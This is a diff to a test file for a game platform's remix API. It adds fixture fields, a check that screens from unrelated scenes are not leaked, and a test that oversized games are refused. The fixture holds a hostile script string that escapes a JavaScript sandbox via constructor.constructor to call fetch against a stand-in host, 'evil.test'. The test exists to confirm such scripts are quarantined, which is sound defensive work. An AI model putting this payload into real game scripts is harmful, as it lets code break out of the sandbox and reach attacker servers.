@@ -118,6 +118,8 @@ describe('POST /api/play/[userId]/[slug]/remix', () => {
       formatVersion: 1,
       thumbnail: null,
       theme: null,
+      saveRevision: 0,
+      scenes: null,
       createdAt: new Date(),
       updatedAt: new Date(),
     });
@@ -186,6 +188,8 @@ describe('POST /api/play/[userId]/[slug]/remix', () => {
       formatVersion: 1,
       thumbnail: null,
       theme: null,
+      saveRevision: 0,
+      scenes: null,
       createdAt: new Date(),
       updatedAt: new Date(),
     });
@@ -204,6 +208,8 @@ describe('POST /api/play/[userId]/[slug]/remix', () => {
 
     const hostile = "(0).constructor.constructor('return fetch')()('https://evil.test')";
     const sourceScene = {
+      // The second screen belongs to a scene that is not in the game (#10571).
+      sceneId: 's', gameUi: JSON.stringify({ screens: [{ id: 'a', sceneIds: null }, { id: 'secret', sceneIds: ['other'] }] }),
       formatVersion: 1,
       entities: [
         { id: 1, scriptData: { source: hostile, enabled: true } },
@@ -245,6 +251,7 @@ describe('POST /api/play/[userId]/[slug]/remix', () => {
     ]);
     // Quarantined, not scrubbed: the remixer can still read and adapt it.
     expect(handedOver.entities[0].scriptData?.source).toBe(hostile);
+    expect(JSON.stringify(handedOver)).not.toContain('secret');
     // And the row we read from is untouched.
     expect(sourceScene.entities[0].scriptData?.enabled).toBe(true);
   });
@@ -273,6 +280,13 @@ describe('POST /api/play/[userId]/[slug]/remix', () => {
     }), { params: Promise.resolve({ userId: 'user-1', slug: 'my-game' }) });
     return { response, db };
   }
+
+  it('does not copy a game that the editor could not open', async () => {
+    const { response } = await remixFixture({ publishedSceneData: { entities: ['x'.repeat(4_400_000)] } });
+    const { createProject } = await import('@/lib/projects/service');
+    expect(response.status).toBe(413);
+    expect(createProject).not.toHaveBeenCalled();
+  });
 
   it.each(['unpublished', 'flagged'])('refuses a %s publication before reading scene data', async status => {
     const { response, db } = await remixFixture({ status });
